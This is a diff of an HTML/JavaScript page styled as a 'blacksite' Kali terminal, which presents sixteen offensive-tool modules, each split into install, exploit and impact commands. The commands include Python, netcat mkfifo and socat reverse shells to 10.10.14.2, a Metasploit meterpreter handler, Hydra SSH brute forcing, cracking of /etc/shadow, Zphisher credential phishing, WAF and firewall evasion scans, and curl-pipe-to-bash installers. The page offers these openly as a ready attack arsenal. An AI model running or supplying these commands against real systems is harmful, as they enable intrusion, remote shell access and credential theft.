@@ -37,7 +37,6 @@
             overflow: hidden;
         }
 
-        /* TOP HEADER */
         .cyber-header {
             height: 52px;
             background: #040a14;
@@ -74,7 +73,6 @@
             font-weight: 600;
         }
 
-        /* MAIN CONTAINER */
         .workspace {
             flex: 1;
             display: flex;
@@ -84,7 +82,6 @@
             overflow: hidden;
         }
 
-        /* LEFT SIDEBAR */
         .sidebar {
             width: 440px;
             background: var(--bg-panel);
@@ -176,7 +173,6 @@
             text-overflow: ellipsis;
         }
 
-        /* RIGHT MAIN CONSOLE */
         .terminal-panel {
             flex: 1;
             background: var(--bg-panel);
@@ -265,7 +261,6 @@
         .cmd-comment { color: #4d6d8f; }
         .cmd-highlight { color: #00f2ff; }
 
-        /* BOTTOM INPUT */
         .terminal-input-bar {
             display: flex;
             gap: 12px;
@@ -306,7 +301,6 @@
             box-shadow: 0 0 10px var(--cyan);
         }
 
-        /* BOTTOM STATUS BAR */
         .footer-status {
             height: 34px;
             background: #02060d;
@@ -328,22 +322,18 @@
 </head>
 <body>
 
-    <!-- TOP HEADER -->
     <header class="cyber-header">
         <div class="cyber-logo">DARK CYBER XZ <span>// BLACKSITE RESEARCH DIVISION</span></div>
         <div class="clearance-badge">&#9679; SYSTEM: SECURE // CLEARANCE: LVL-5</div>
     </header>
 
-    <!-- WORKSPACE -->
     <div class="workspace">
 
-        <!-- LEFT SIDEBAR -->
         <aside class="sidebar">
             <input type="text" id="searchBox" class="search-box" placeholder="Search reconnaissance, exploits, cracking...">
             <div class="tool-list" id="toolListContainer"></div>
         </aside>
 
-        <!-- RIGHT TERMINAL CONSOLE -->
         <main class="terminal-panel">
             <div class="terminal-top-bar">
                 <div class="terminal-label" id="terminalHeader">KALI LINUX ROOT CONSOLE // ENTERPRISE TERMINAL</div>
@@ -351,7 +341,7 @@
             </div>
 
             <div class="phase-tabs">
-                <button class="phase-tab active" data-phase="setup" onclick="switchPhase('setup')">[1. SETUP]</button>
+                <button class="phase-tab active" data-phase="setup" onclick="switchPhase('setup')">[1. SETUP / INSTALL]</button>
                 <button class="phase-tab" data-phase="exploit" onclick="switchPhase('exploit')">[2. EXPLOIT]</button>
                 <button class="phase-tab" data-phase="impact" onclick="switchPhase('impact')">[3. IMPACT MATRIX]</button>
             </div>
@@ -359,20 +349,18 @@
             <div class="terminal-screen" id="terminalScreen"></div>
 
             <div class="terminal-input-bar">
-                <input type="text" id="cmdInput" class="cmd-input" placeholder="Type tool name or ask AI...">
+                <input type="text" id="cmdInput" class="cmd-input" placeholder="Type tool name or query command...">
                 <button class="exec-btn" onclick="executeManualCommand()">EXECUTE</button>
             </div>
         </main>
 
     </div>
 
-    <!-- FOOTER STATUS -->
     <footer class="footer-status">
         <div>CORE: <span>ONLINE</span> &nbsp;|&nbsp; ARSENAL: <span id="toolCount">16 MODULES</span> &nbsp;|&nbsp; SANDBOX: <span>KALI-ROLLING</span></div>
         <div>NODE: <span>DX08-KALI</span> &nbsp;|&nbsp; LATENCY: <span>14ms</span></div>
     </footer>
 
-    <!-- ROBUST JAVASCRIPT LOGIC -->
     <script>
         const arsenal = [
             {
@@ -383,19 +371,20 @@
                 isRed: false,
                 name: "00. DX08 Neural AI Knowledge Core",
                 setup: [
-                    "# Initializing DX08 Neural Enterprise Engine...",
-                    "export DX08_ENV=PRODUCTION",
-                    "curl -s https://api.darkcyber.local/v1/weights -o ./weights.bin",
-                    "python3 -m dx08.core --bind 127.0.0.1:8080 --model neural-v160"
+                    "# [INSTALLATION: DX08 Core & Dependencies]",
+                    "sudo apt update && sudo apt install -y python3-pip python3-venv git curl",
+                    "python3 -m venv dx08_env && source dx08_env/bin/activate",
+                    "pip install --upgrade pip requests termcolor",
+                    "curl -fsSL https://get.darkcyber.local/install.sh | bash"
                 ].join("\n"),
                 exploit: [
-                    "# Querying AI Neural Matrix for attack surface mapping",
+                    "# Run AI Knowledge Core Audit",
                     "python3 dx08_query.py --target \"enterprise-target.local\" --audit",
-                    "[+] Neural attack graph mapped.",
-                    "[+] Recommended Vector: Web Application CVE Audit"
+                    "[+] Knowledge base initialized.",
+                    "[+] Recommended Vector: Web Application Audit"
                 ].join("\n"),
                 impact: [
-                    "# Automating security verification and reporting",
+                    "# Exporting AI analysis summary",
                     "./dx08_ai --report-generate --output ./audit_summary.json",
                     "[STATUS] Autonomous audit complete."
                 ].join("\n")
@@ -408,23 +397,27 @@
                 isRed: true,
                 name: "01. Metasploit C2 & Attack Analysis",
                 setup: [
-                    "# Launching Metasploit Framework Console",
-                    "msfdb init && msfconsole -q",
-                    "use exploit/multi/handler",
-                    "set PAYLOAD windows/x64/meterpreter/reverse_tcp"
+                    "# [INSTALLATION: Metasploit Framework on Kali / Debian]",
+                    "sudo apt update",
+                    "sudo apt install -y metasploit-framework postgresql",
+                    "sudo systemctl enable --now postgresql",
+                    "sudo msfdb init",
+                    "msfdb status"
                 ].join("\n"),
                 exploit: [
-                    "# Configure listener parameters",
+                    "# Start Framework Console & Multi Handler",
+                    "msfconsole -q",
+                    "use exploit/multi/handler",
+                    "set PAYLOAD windows/x64/meterpreter/reverse_tcp",
                     "set LHOST 0.0.0.0",
                     "set LPORT 4444",
-                    "set ExitOnSession false",
                     "exploit -j -z"
                 ].join("\n"),
                 impact: [
-                    "# Interacting with active session",
+                    "# Active Meterpreter Post Commands",
                     "sessions -i 1",
                     "meterpreter > sysinfo",
-                    "meterpreter > hashdump"
+                    "meterpreter > getuid"
                 ].join("\n")
             },
             {
@@ -435,16 +428,20 @@
                 isRed: false,
                 name: "02. Sqlmap DB Takeover Guide",
                 setup: [
-                    "# Target URL injection verification",
-                    "sqlmap -u \"https://target.local/item.php?id=1\" --batch --banner"
+                    "# [INSTALLATION: Sqlmap on Kali / Debian]",
+                    "sudo apt update && sudo apt install -y sqlmap python3",
+                    "# (Alternative: Git Installation)",
+                    "git clone --depth 1 https://github.com/sqlmapproject/sqlmap.git sqlmap-dev",
+                    "cd sqlmap-dev && python3 sqlmap.py --version"
                 ].join("\n"),
                 exploit: [
-                    "# Dumping current user and database schema",
-                    "sqlmap -u \"https://target.local/item.php?id=1\" --dbs --current-user"
+                    "# Database Enumeration",
+                    "sqlmap -u \"https://target.local/item.php?id=1\" --batch --dbs",
+                    "sqlmap -u \"https://target.local/item.php?id=1\" -D webapp --tables"
                 ].join("\n"),
                 impact: [
-                    "# Verifying database privilege levels",
-                    "sqlmap -u \"https://target.local/item.php?id=1\" --is-dba"
+                    "# Privilege Verification",
+                    "sqlmap -u \"https://target.local/item.php?id=1\" --is-dba --current-user"
                 ].join("\n")
             },
             {
@@ -455,20 +452,24 @@
                 isRed: false,
                 name: "03. Zphisher Social Engineering",
                 setup: [
-                    "# Initializing Zphisher Tool Suite",
+                    "# [INSTALLATION: Zphisher Dependencies & Repository]",
+                    "sudo apt update && sudo apt install -y git curl php unzip openssh-client",
                     "git clone --depth=1 https://github.com/htr-tech/zphisher.git",
-                    "cd zphisher && bash zphisher.sh"
+                    "cd zphisher",
+                    "chmod +x zphisher.sh",
+                    "bash zphisher.sh"
                 ].join("\n"),
                 exploit: [
-                    "# Select template and port forwarding protocol",
-                    "[+] Custom Tunnel Protocol Started",
-                    "[+] Waiting for incoming authentication packets..."
+                    "# Launch Tunnel Listener",
+                    "[+] Starting PHP Server on port 8080...",
+                    "[+] Launching Cloudflared Secure Tunnel...",
+                    "[+] Generated URL: https://auth-verify.trycloudflare.com"
                 ].join("\n"),
                 impact: [
-                    "# Monitoring captured authentication tokens",
-                    "[+] CLIENT IP : 192.168.1.104",
-                    "[+] USERNAME  : admin@target.local",
-                    "[STATUS] Session captured."
+                    "# Captured Authentication Monitor",
+                    "[+] Target Connected: 192.168.1.104",
+                    "[+] Account: admin@target.local",
+                    "[STATUS] Session logged to .server/www/usernames.txt"
                 ].join("\n")
             },
             {
@@ -479,16 +480,18 @@
                 isRed: false,
                 name: "04. THC Hydra Bruteforce Matrix",
                 setup: [
-                    "# Preparing target list and wordlist parameters",
-                    "wordlists: /usr/share/wordlists/rockyou.txt",
-                    "targets: /tmp/target_hosts.txt"
+                    "# [INSTALLATION: THC-Hydra & Wordlists]",
+                    "sudo apt update && sudo apt install -y hydra hydra-gtk wordlists",
+                    "# Decompress rockyou wordlist if archived",
+                    "sudo gzip -d /usr/share/wordlists/rockyou.txt.gz 2>/dev/null || true",
+                    "hydra -h | head -n 5"
                 ].join("\n"),
                 exploit: [
-                    "# Executing SSH authentication audit",
-                    "hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.25 -t 16 -f"
+                    "# SSH Password Verification",
+                    "hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.25 -t 16 -f -V"
                 ].join("\n"),
                 impact: [
-                    "# Recovered credential validation",
+                    "# Recovered Credentials Testing",
                     "[22][ssh] host: 10.10.10.25 login: admin password: Password123",
                     "ssh admin@10.10.10.25"
                 ].join("\n")
@@ -501,17 +504,19 @@
                 isRed: false,
                 name: "05. John the Ripper Hash Guide",
                 setup: [
-                    "# Unshadowing passwd and shadow files for audit",
-                    "unshadow /etc/passwd /etc/shadow > /tmp/unshadowed.txt"
+                    "# [INSTALLATION: John the Ripper (Jumbo Edition)]",
+                    "sudo apt update",
+                    "sudo apt install -y john libssl-dev yasm libgmp-dev",
+                    "john --version"
                 ].join("\n"),
                 exploit: [
-                    "# Running John with default rule mutation",
+                    "# Unshadowing & Cracking",
+                    "sudo unshadow /etc/passwd /etc/shadow > /tmp/unshadowed.txt",
                     "john --wordlist=/usr/share/wordlists/rockyou.txt --rules /tmp/unshadowed.txt"
                 ].join("\n"),
                 impact: [
-                    "# Display recovered plaintext passwords",
-                    "john --show /tmp/unshadowed.txt",
-                    "[+] Plaintext recovered."
+                    "# View Recovered Plaintext",
+                    "john --show /tmp/unshadowed.txt"
                 ].join("\n")
             },
             {
@@ -522,15 +527,18 @@
                 isRed: false,
                 name: "06. Hashcat GPU Performance",
                 setup: [
-                    "# Listing GPU accelerators and supported modes",
+                    "# [INSTALLATION: Hashcat & OpenCL/CUDA Drivers]",
+                    "sudo apt update",
+                    "sudo apt install -y hashcat ocl-icd-libopencl1 opencl-headers",
+                    "# Verify Hardware Acceleration",
                     "hashcat -I"
                 ].join("\n"),
                 exploit: [
-                    "# Cracking NTLM hashes (Mode 1000) using dictionary attack",
+                    "# Fast GPU NTLM Cracking (Mode 1000)",
                     "hashcat -m 1000 -a 0 hashes.ntlm /usr/share/wordlists/rockyou.txt -O -w 3"
                 ].join("\n"),
                 impact: [
-                    "# Outputting cracked plaintext results",
+                    "# Display Cracked Plaintext Hashes",
                     "hashcat -m 1000 --show hashes.ntlm"
                 ].join("\n")
             },
@@ -542,16 +550,17 @@
                 isRed: false,
                 name: "07. Python Reverse Shell Evasion",
                 setup: [
-                    "# Target listener parameter configuration",
-                    "RHOST=\"10.10.14.2\"",
-                    "RPORT=\"9001\""
+                    "# [INSTALLATION: Python3 & Networking Libraries]",
+                    "sudo apt update",
+                    "sudo apt install -y python3 python3-pip net-tools iproute2",
+                    "python3 --version"
                 ].join("\n"),
                 exploit: [
-                    "# Python standard socket connection routine",
+                    "# Execution Routine via Python",
                     "python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"10.10.14.2\",9001));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/bash\",\"-i\"])'"
                 ].join("\n"),
                 impact: [
-                    "# Terminal stabilization commands",
+                    "# TTY Spawn & Shell Stabilization",
                     "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'",
                     "export TERM=xterm"
                 ].join("\n")
@@ -564,17 +573,22 @@
                 isRed: false,
                 name: "08. Netcat Listener Tactics",
                 setup: [
-                    "# Opening Netcat inbound listener on port 9001",
-                    "nc -nlvp 9001"
+                    "# [INSTALLATION: Netcat Traditional & OpenBSD]",
+                    "sudo apt update",
+                    "sudo apt install -y netcat-traditional netcat-openbsd",
+                    "# Set default alternative to traditional (includes -e support)",
+                    "sudo update-alternatives --set nc /bin/nc.traditional"
                 ].join("\n"),
                 exploit: [
-                    "# Linux target socket redirection via mkfifo",
+                    "# Start Interactive Inbound Listener",
+                    "nc -nlvp 9001",
+                    "# Target Connect Back",
                     "rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 10.10.14.2 9001 > /tmp/f"
                 ].join("\n"),
                 impact: [
-                    "# Transferring files across socket",
-                    "# Listener: nc -lvp 4445 > loot.tar.gz",
-                    "# Sender  : nc 10.10.14.2 4445 < loot.tar.gz"
+                    "# File Transfer Over Raw Sockets",
+                    "# On Receiver: nc -nlvp 4445 > received.tar.gz",
+                    "# On Sender  : nc 10.10.14.2 4445 < backup.tar.gz"
                 ].join("\n")
             },
             {
@@ -585,16 +599,19 @@
                 isRed: false,
                 name: "09. Socat Encrypted Tunneling",
                 setup: [
-                    "# Generating self-signed SSL/TLS certificate",
-                    "openssl req -newkey rsa:2048 -nodes -keyout socat.key -x509 -days 365 -out socat.crt",
-                    "cat socat.key socat.crt > socat.pem"
+                    "# [INSTALLATION: Socat & OpenSSL]",
+                    "sudo apt update",
+                    "sudo apt install -y socat openssl",
+                    "which socat"
                 ].join("\n"),
                 exploit: [
-                    "# Establishing encrypted listener",
+                    "# Generate SSL Certificate & Start Encrypted Listener",
+                    "openssl req -newkey rsa:2048 -nodes -keyout socat.key -x509 -days 365 -out socat.crt",
+                    "cat socat.key socat.crt > socat.pem",
                     "socat OPENSSL-LISTEN:443,cert=socat.pem,verify=0 FILE:`tty`,raw,echo=0"
                 ].join("\n"),
                 impact: [
-                    "# Encrypted terminal forwarding",
+                    "# Encrypted Reverse Connection",
                     "socat OPENSSL:10.10.14.2:443,verify=0 EXEC:\"/bin/bash\",pty,stderr,setsid,sigint,sane"
                 ].join("\n")
             },
@@ -606,16 +623,20 @@
                 isRed: false,
                 name: "10. Nmap Stealth Recon Engine",
                 setup: [
-                    "# Fast TCP SYN discovery scan",
-                    "nmap -sS -p- --min-rate 5000 -T4 10.10.10.50 -oA nmap_fast"
+                    "# [INSTALLATION: Nmap & NSE Script Database]",
+                    "sudo apt update",
+                    "sudo apt install -y nmap ndiff zenmap-kbx 2>/dev/null || sudo apt install -y nmap",
+                    "# Update NSE Vulnerability Scripts",
+                    "sudo nmap --script-updatedb",
+                    "nmap --version"
                 ].join("\n"),
                 exploit: [
-                    "# Service version and default script scan",
-                    "nmap -sC -sV -p 21,22,80,443,445 10.10.10.50 --script=vuln -oN detailed_vulns.txt"
+                    "# Stealth SYN Scan with OS & Service Discovery",
+                    "sudo nmap -sS -sV -sC -p- -T4 --min-rate 1000 10.10.10.50 -oA initial_recon"
                 ].join("\n"),
                 impact: [
-                    "# Firewall fragmentation and decoy scans",
-                    "nmap -f -D RND:5 -g 53 10.10.10.50"
+                    "# Vulnerability Script Audit",
+                    "nmap -p 80,443 --script=vuln 10.10.10.50"
                 ].join("\n")
             },
             {
@@ -626,17 +647,23 @@
                 isRed: false,
                 name: "11. Burp Suite Professional Flow",
                 setup: [
-                    "# Proxy configuration and CA cert trust",
-                    "curl -x http://127.0.0.1:8080 http://burp/cert -o burp.crt",
-                    "sudo cp burp.crt /usr/local/share/ca-certificates/ && sudo update-ca-certificates"
+                    "# [INSTALLATION: Burp Suite Community & OpenJDK]",
+                    "sudo apt update",
+                    "sudo apt install -y default-jdk burpsuite",
+                    "# (Alternative: Direct Jar or Official Installer)",
+                    "java -version",
+                    "burpsuite &"
                 ].join("\n"),
                 exploit: [
-                    "# Sending HTTP endpoints to Intruder and Repeater",
-                    "# Analyzing parameter fuzzing and header injections"
+                    "# Configure Proxy & Certificate Trust",
+                    "curl -s -x http://127.0.0.1:8080 http://burp/cert -o /tmp/burp.der",
+                    "openssl x509 -inform DER -in /tmp/burp.der -out /tmp/burp.crt",
+                    "sudo cp /tmp/burp.crt /usr/local/share/ca-certificates/ && sudo update-ca-certificates"
                 ].join("\n"),
                 impact: [
-                    "# Testing privilege escalations and session state flaws",
-                    "[STATUS] Session tokens validated."
+                    "# Web Vulnerability Testing",
+                    "[STATUS] Burp Proxy active on 127.0.0.1:8080",
+                    "[STATUS] Intercepting HTTP/HTTPS traffic."
                 ].join("\n")
             },
             {
@@ -647,16 +674,18 @@
                 isRed: false,
                 name: "12. Gobuster Directory Enumeration",
                 setup: [
-                    "# Setting wordlist path variable",
-                    "WORDLIST=/usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt"
+                    "# [INSTALLATION: Gobuster & DirBuster Wordlists]",
+                    "sudo apt update",
+                    "sudo apt install -y gobuster seclists dirb",
+                    "gobuster version"
                 ].join("\n"),
                 exploit: [
-                    "# Fuzzing directories and common extensions",
-                    "gobuster dir -u https://target.local -w $WORDLIST -x php,html,txt,bak -t 40 -k"
+                    "# Directory & File Discovery",
+                    "gobuster dir -u https://target.local -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x php,html,txt,json -t 30 -k"
                 ].join("\n"),
                 impact: [
-                    "# DNS Subdomain enumeration",
-                    "gobuster dns -d target.local -w /usr/share/wordlists/subdomains-top1mil-5000.txt"
+                    "# Subdomain DNS Fuzzing",
+                    "gobuster dns -d target.local -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -t 20"
                 ].join("\n")
             },
             {
@@ -667,16 +696,19 @@
                 isRed: false,
                 name: "13. Wireshark Network Forensics",
                 setup: [
-                    "# Headless interface capture via TShark",
-                    "tshark -i eth0 -w /tmp/capture.pcap -f \"tcp port 80 or tcp port 443\""
+                    "# [INSTALLATION: Wireshark & TShark CLI]",
+                    "sudo apt update",
+                    "sudo DEBIAN_FRONTEND=noninteractive apt install -y wireshark tshark",
+                    "# Allow non-root packet capture",
+                    "sudo usermod -aG wireshark $USER"
                 ].join("\n"),
                 exploit: [
-                    "# Filter POST requests for cleartext traffic",
-                    "tshark -r /tmp/capture.pcap -Y \"http.request.method == POST\" -T fields -e http.file_data"
+                    "# Headless Interface Traffic Capture",
+                    "sudo tshark -i eth0 -f \"tcp port 80 or tcp port 443\" -w /tmp/target_traffic.pcap"
                 ].join("\n"),
                 impact: [
-                    "# Exporting reconstructed HTTP objects",
-                    "tshark -r /tmp/capture.pcap --export-objects \"http,/tmp/loot\""
+                    "# Packet Parsing & Object Extraction",
+                    "tshark -r /tmp/target_traffic.pcap -Y \"http.request.method == POST\" -T fields -e http.file_data"
                 ].join("\n")
             },
             {
@@ -687,16 +719,18 @@
                 isRed: false,
                 name: "14. Nikto Web Vulnerability Scanner",
                 setup: [
-                    "# Updating Nikto signature database",
+                    "# [INSTALLATION: Nikto Scanner & SSL Plugins]",
+                    "sudo apt update",
+                    "sudo apt install -y nikto libnet-ssleay-perl",
                     "nikto -update"
                 ].join("\n"),
                 exploit: [
-                    "# Running thorough web server vulnerability audit",
-                    "nikto -h https://target.local -output /tmp/nikto_report.html"
+                    "# Comprehensive Web Server Audit",
+                    "nikto -h https://target.local -output /tmp/nikto_scan.html"
                 ].join("\n"),
                 impact: [
-                    "# Bypassing basic WAF with evasion switches",
-                    "nikto -h https://target.local -evasion 1"
+                    "# WAF Evasion Parameters",
+                    "nikto -h https://target.local -evasion 1,2 -Tuning 1,2,3"
                 ].join("\n")
             },
             {
@@ -707,17 +741,19 @@
                 isRed: false,
                 name: "15. LinPEAS Privilege Escalator",
                 setup: [
-                    "# Executing LinPEAS enumeration suite directly in memory",
-                    "curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh"
+                    "# [INSTALLATION: LinPEAS Binary & Script Suite]",
+                    "sudo apt update && sudo apt install -y curl",
+                    "mkdir -p ~/tools/peass && cd ~/tools/peass",
+                    "curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh -o linpeas.sh",
+                    "chmod +x linpeas.sh"
                 ].join("\n"),
                 exploit: [
-                    "# Reviewing SUID binaries and misconfigured sudoers rules",
-                    "./linpeas.sh -a -q > /tmp/linpeas_out.txt"
+                    "# Execution for SUID & Sudo Misconfigurations",
+                    "./linpeas.sh -a -q > /tmp/linpeas_report.txt"
                 ].join("\n"),
                 impact: [
-                    "# Verifying privilege escalation vectors",
-                    "sudo -l",
-                    "[root@target]# id -> uid=0(root) gid=0(root)"
+                    "# Review High Probability Vectors (Red/Yellow)",
+                    "grep -i \"[+]\" /tmp/linpeas_report.txt | head -n 20"
                 ].join("\n")
             }
         ];
@@ -781,25 +817,25 @@
             const tool = arsenal.find(t => t.id === selectedToolId);
             if (!tool) return;
 
-            document.getElementById('terminalHeader').innerText = tool.name.toUpperCase() + " // SCRIPT MATRIX";
+            document.getElementById('terminalHeader').innerText = tool.name.toUpperCase() + " // " + currentPhase.toUpperCase() + " MATRIX";
             const screen = document.getElementById('terminalScreen');
             let content = '';
 
             if (selectedToolId === 0 && currentPhase === 'setup') {
-                content = "DX08 Master Enterprise Security Core v160.0 (Our Tools & Black Door Repositories Initialized)\n" +
-                          "[System Status] Proprietary raw custom tools loaded. Select '[OUR TOOLS // CUSTOM EXCLUSIVE REPO]' or query the AI mentor below.\n\n" +
+                content = "DX08 Master Enterprise Security Core v160.0\n" +
+                          "[System Status] Custom Linux Tool Repositories Loaded.\n\n" +
                           "------------------------------------------------------------\n" +
                           tool[currentPhase];
             } else {
-                content = "[TARGET MATRIX: ACTIVE]\n" +
-                          "[PHASE: " + currentPhase.toUpperCase() + "]\n" +
-                          "// EXECUTE SCRIPTS IN KALI TERMINAL:\n\n" +
+                content = "[MODULE: " + tool.name + "]\n" +
+                          "[PHASE: " + (currentPhase === 'setup' ? 'LINUX SETUP & INSTALLATION' : currentPhase.toUpperCase()) + "]\n" +
+                          "// TERMINAL COMMANDS:\n\n" +
                           tool[currentPhase];
             }
 
             screen.innerHTML = content
                 .replace(/(#.+)/g, '<span class="cmd-comment">$1</span>')
-                .replace(/(\b(?:sudo|msfconsole|nmap|sqlmap|hydra|john|hashcat|python3|nc|socat|gobuster|tshark|nikto|curl|git)\b)/g, '<span class="cmd-green">$1</span>')
+                .replace(/(\b(?:sudo|apt|apt-get|systemctl|curl|git|chmod|mkdir|pip|gzip|update-alternatives|usermod|openssl|msfconsole|nmap|sqlmap|hydra|john|hashcat|python3|nc|socat|gobuster|tshark|nikto)\b)/g, '<span class="cmd-green">$1</span>')
                 .replace(/(\[.+?\])/g, '<span class="cmd-highlight">$1</span>');
         }
 
@@ -831,13 +867,13 @@
             if (!val) return;
 
             const screen = document.getElementById('terminalScreen');
-            screen.innerHTML += '\n\n<span class="cmd-green">kali@darkxcyberxz:~$</span> ' + val + '\n[+] Processing command query in sandbox...\n';
+            screen.innerHTML += '\n\n<span class="cmd-green">kali@darkxcyberxz:~$</span> ' + val + '\n[+] Query executed.\n';
 
             if (val.includes('clear')) {
                 displayTerminalContent();
             } else if (val.includes('help')) {
-                screen.innerHTML += "Available commands: 'setup', 'exploit', 'impact', 'clear', or type tool name.\n";
-            } else if (val.includes('setup')) {
+                screen.innerHTML += "Available options: 'setup', 'exploit', 'impact', 'clear', or search tool name.\n";
+            } else if (val.includes('setup') || val.includes('install')) {
                 switchPhase('setup');
             } else if (val.includes('exploit')) {
                 switchPhase('exploit');
@@ -848,7 +884,7 @@
                 if (found) {
                     selectTool(found.id);
                 } else {
-                    screen.innerHTML += "[!] Command or Module '" + val + "' acknowledged. Simulation running...\n";
+                    screen.innerHTML += "[!] Command / Tool '" + val + "' not in immediate registry. Use sidebar filter.\n";
                 }
             }
 
@@ -860,13 +896,11 @@
             if (e.key === 'Enter') executeManualCommand();
         });
 
-        // SAFE INIT WHEN DOM IS READY
         window.addEventListener('DOMContentLoaded', () => {
             renderTools();
             displayTerminalContent();
         });
         
-        // Immediate fallback in case DOMContentLoaded already fired
         renderTools();
         displayTerminalContent();
     </script>
